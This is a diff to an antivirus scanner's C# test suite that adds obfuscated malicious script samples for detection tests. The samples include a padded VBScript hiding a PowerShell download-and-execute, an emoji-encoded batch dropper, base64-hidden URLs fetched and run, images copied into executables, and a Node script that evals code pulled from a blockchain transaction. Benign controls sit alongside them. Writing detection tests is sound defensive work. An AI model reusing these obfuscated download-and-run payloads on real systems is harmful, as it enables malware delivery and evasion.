@@ -191,6 +191,43 @@ internal static class ScriptBrainTests
 
         WebTests(truth, url);
 
+        // 13. Défauts vus au labo le 18/12 : gros VBScript qui bâtit sa commande, batch aux noms en émojis, image qui devient
+        // programme, adresses dans un texte encodé, code noyé sous des calculs inutiles.
+        string parentheses = "Function Duis ([String]$Con){$Eff='';For($Orn=4;$Orn -lt $Con.Length-1;$Orn+=(4+1)){$Eff+=$Con.'Substring'($Orn,1)}$Eff}";
+        string hiddenRun = parentheses + ";$a=Duis '" + Stride(S("(New-Object Net.Web", "Client).Download", "String('") + url + "a')") + "';.(Duis '" + Stride(S("i", "ex")) + "') $a";
+        var grosVbs = new System.Text.StringBuilder("Afh = \"\"\r\n");
+        for (int at = 0; at < hiddenRun.Length; at += 12)
+        {
+            grosVbs.Append("Afh = Afh + \"").Append(hiddenRun, at, Math.Min(12, hiddenRun.Length - at)).Append("\"\r\n");
+            for (int k = 0; k < 220; k++)
+            {
+                grosVbs.Append("Afh = Afh + \"\"\r\nDim n").Append(at).Append('x').Append(k).Append("\r\n");
+            }
+        }
+
+        grosVbs.Append(S("CreateObject(\"WScr", "ipt.Shell\").Run \"power", "shell.exe \" & Chr(34) & Afh & Chr(34), 0\r\n"));
+        var lecture = System.Diagnostics.Stopwatch.StartNew();
+        Caught($"gros VBScript qui bâtit sa commande morceau par morceau ({grosVbs.Length / 1024} Ko)", grosVbs.ToString(), "Commande.vbs");
+        truth($"Cerveau scripts : gros VBScript lu sans s'éterniser ({lecture.ElapsedMilliseconds} ms)", lecture.Elapsed < TimeSpan.FromSeconds(30), "ni blocage, ni mémoire épuisée");
+        truth("Déplieur : calcul écrit dans un pas de boucle", ScriptUnfolder.Arithmetic("(5+1)){") == 6 && ScriptUnfolder.Arithmetic("2*(3 - 1)") == 4 &&
+            ScriptUnfolder.Arithmetic("$x") is null && ScriptUnfolder.Arithmetic("(5+") is null, "6, 4, rien, rien");
+
+        string face = "\u250c( \u0ca0_\u0ca0)\u2518";
+        string letters = S("power", "shell -w hid", "den -c \"(New-Object Net.Web", "Client).Download", "File('") + url + "a','C:\\Users\\Public\\a.exe');sta" + "rt C:\\Users\\Public\\a.exe\"";
+        string pool = new string(letters.Where(char.IsLetter).Distinct().ToArray());
+        string emoji = "@echo off\r\n%public:~4,1%%public:~5,1%t \"\u8272\u827e=" + pool + "\"\r\n" +
+                       string.Concat(letters.Select(ch => pool.Contains(ch) ? $"%\u8272\u827e:~{pool.IndexOf(ch)},1%%{face}^{face}%" : ch.ToString())) + "\r\n";
+        Caught("Batch aux noms de variables en émojis", emoji, "Koala.bat");
+        Caught("image recopiée en programme puis lancée", "$t=$env:temp; cp Photos\\p1.jpg $t\\RuntimeBroker.exe; cp Photos\\p2.jpg $t\\umpdc.dll; start $t\\RuntimeBroker.exe\r\n", "Liste.ps1");
+        string sites = Convert.ToBase64String(System.Text.Encoding.UTF8.GetBytes("{\"u\":[\"https://www.essai-un.invalid/e\",\"https://www.essai-deux.invalid/e\",\"https://www.essai-trois.invalid/e\"]}"));
+        Caught("adresses cachées dans un texte encodé", S("$c = [Text.Encoding]::UTF8.GetString([Convert]::From", "Base64String('") + sites + "')) | ConvertFrom-Json\r\nforeach ($u in $c.u) { $f = Join-Path $env:TEMP 'b.ps1'\r\n" +
+            S("Invoke-Web", "Request -Uri $u -OutFile $f\r\n& power", "shell.exe -NoProfile -File $f }\r\n"), "Installe.ps1");
+        var junk = Scan(string.Concat(Enumerable.Range(1, 60).Select(k => $"$v{k} = ([int]((((0x{k * 7919:X}L) + {k + 400}L + {k + 90}L) - {k + 90}L - {k + 400}L)))\r\n")), "Calcul.ps1");
+        truth($"Cerveau scripts : code noyé sous des calculs inutiles ({junk.Score})", junk.Score >= 70 && junk.ThreatName == "Rempart:Script/Obfuscated.Junk", "alerte, et neutralisé s'il vient d'Internet");
+        Calm("calcul de somme de contrôle", "function Get-Crc([byte[]]$b) { $r = 0xffffffffL\r\nforeach ($x in $b) { $r = ($r -shr 8) -bxor $t[($r -band 0xff) -bxor $x] }\r\n[void]$r\r\n1..8 | Out-Null\r\n$r -bxor 0xffffffffL }\r\n", "crc.ps1");
+        Calm("copie d'images et d'un programme", "Copy-Item .\\images\\logo.png .\\dist\\logo.png\r\nCopy-Item notice.pdf dist\\notice.pdf; Copy-Item .\\src\\app.exe .\\dist\\app.exe\r\nStart-Process .\\dist\\app.exe\r\n", "publie.ps1");
+        Calm("batch avec des pourcentages", "@echo off\r\nset \"NOM=Essai\"\r\necho Installation de %NOM% a 50% et bientot 100%\r\nfor %%f in (*.txt) do echo %%f %%~nf\r\ncopy \"%~dp0app.exe\" \"%ProgramFiles%\\%NOM%\\app.exe\"\r\necho %1 %2\r\n", "pose.bat");
+
         // Gestes ordinaires voisins : aucun avis.
         Calm("Batch qui télécharge et décompresse un outil dans son dossier",
             "@echo off\r\nsetlocal\r\ncd /d \"%~dp0\"\r\n" + S("cu", "rl -L -o tools.zip https://example.com/tools.zip\r\n") + "if errorlevel 1 exit /b 1\r\n" +
@@ -279,6 +316,12 @@ internal static class ScriptBrainTests
             S("const p = path.join(os.tmpdir(), 'upd.exe'); const r = await fetch('", url, "u.bin'); fs.writeFileSync(p, Buffer.from(await r.arrayBuffer())); spa", "wn(p, [], { detached: true }).unref();\n"), "maj.mjs", "Downloader", 70);
         Bad("page web qui place une commande dans le presse-papiers", "document.addEventListener('DOMContentLoaded', function () { var b = document.getElementById('v'); b.addEventListener('click', function () {\n" +
             S(" var t = document.createElement('textarea'); t.value = 'power", "shell -w h -c \"iw", "r ", url, "x | ie", "x\"'; document.body.appendChild(t); t.select(); document.execCommand('copy'); }); });\n"), "verif.js", "PastedCommand", 85);
+
+        // Code rangé dans une chaîne de blocs : les adresses des nœuds sont brouillées dans le script.
+        string Veiled(string t) => "[" + string.Join(",", t.Select(c => (c ^ 23).ToString(System.Globalization.CultureInfo.InvariantCulture))) + "].map(function(c){return String.fromCharCode(c^23)}).join(\"\")";
+        Bad("code lu dans une chaîne de blocs", "var h=require('https');function q(m,p,f){var r=h.request({hostname:" + Veiled("eth.noeud-essai.invalid") + ",path:'/',method:'POST'},function(s){var d='';s.on('data',function(c){d+=c});s.on('end',function(){f(JSON.parse(d).result)})});" +
+            S("r.write(JSON.stringify({jsonrpc:'2.0',method:m,params:p,id:1}));r.end()}q('eth_blockNumber',[],function(n){q('eth_getBlockByNumber',['0x'+parseInt(n,16).toString(16),true],function(b){ev", "al(Buffer.from(b.transactions[0].input.slice(2),'hex').toString('utf8'))})});"), "bloc.js", "EtherHiding", 85);
+        Fine("portefeuille qui consulte un nœud public", "const https = require('https'); const r = https.request('https://eth.noeud-essai.invalid', { method: 'POST' }, s => { let d = ''; s.on('data', c => d += c); s.on('end', () => console.log(parseInt(JSON.parse(d).result, 16))); }); r.write(JSON.stringify({ jsonrpc: '2.0', id: 1, method: 'eth_getBalance', params: ['0x" + new string('a', 40) + "', 'latest'] })); r.end();\n", "solde.js");
 
         Fine("serveur Node ordinaire", "const express = require('express'); const app = express(); const fs = require('fs'); app.get('/', (q, r) => r.send(fs.readFileSync('index.html', 'utf8'))); app.listen(3000);\n", "serveur.js");
         Fine("outil Node qui compile", "const { execSync } = require('child_process'); const fs = require('fs'); execSync('git rev-parse HEAD'); execSync('tsc -p .'); fs.writeFileSync('dist/version.json', '{}');\n", "build.js");
